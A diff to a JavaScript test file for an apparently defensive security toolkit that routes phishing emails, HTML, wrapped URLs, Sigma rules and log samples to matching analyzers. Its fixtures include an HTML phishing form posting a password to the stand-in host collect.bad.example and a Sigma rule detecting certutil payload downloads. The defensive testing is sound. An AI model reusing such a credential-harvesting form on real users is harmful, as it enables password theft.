@@ -35,7 +35,7 @@ UEsDBBQAAAAIAA==
 --==BOUNDARY==--`;
 
 const cases = [
-  ["full .eml with attachment", EML, "eml-attachment-extractor"],
+  ["full .eml with attachment", EML, "phishing-triage"],
   ["raw email headers", HEADERS, "email-header-analyzer"],
   ["HTML with a form", `<!DOCTYPE html><html><body><a href="https://login.portal.example/reset">Reset</a><form action="https://collect.bad.example/p" method="post"><input name="pw"></form></body></html>`, "html-link-inspector"],
   ["Safe Links URL", "https://eur01.safelinks.protection.outlook.com/?url=https%3A%2F%2Fpay.invoice.example%2Flogin&data=05%7C01&reserved=0", "url-unwrapper"],
@@ -84,8 +84,8 @@ for (const [name, text, slug] of cases) {
   });
 }
 
-test("detect: .eml lists the header analyzer second", () => {
-  assert.equal(slugs(EML)[1], "email-header-analyzer");
+test("detect: .eml lists the phishing report, then the attachment extractor and the header analyzer", () => {
+  assert.deepEqual(slugs(EML).slice(0, 3), ["phishing-triage", "eml-attachment-extractor", "email-header-analyzer"]);
 });
 
 test("detect: tools that may not exist yet route only when present", () => {
@@ -130,4 +130,11 @@ test("detect: 1 MB input finishes quickly", () => {
 test("a Sigma rule routes to the Sigma converter", () => {
   const rule = "title: Certutil download\nlogsource:\n  product: windows\n  category: process_creation\ndetection:\n  selection:\n    Image|endswith: '\\\\certutil.exe'\n    CommandLine|contains: 'urlcache'\n  condition: selection\nlevel: high\n";
   assert.equal(detect(rule)[0].slug, "sigma-converter");
+});
+
+test("detect: process creation events → process-tree, sign-in logs → signin-log-analyzer", () => {
+  const sysmon = '<Event><System><EventID>1</EventID></System><EventData><Data Name="Image">C:\\Windows\\System32\\cmd.exe</Data></EventData></Event>';
+  assert.equal(top(sysmon), "process-tree");
+  const ssh = "Dec 20 10:00:01 web01 sshd[2211]: Failed password for invalid user admin from 203.0.113.9 port 50122 ssh2\nDec 20 10:00:03 web01 sshd[2213]: Failed password for root from 203.0.113.9 port 50124 ssh2";
+  assert.equal(top(ssh), "signin-log-analyzer");
 });
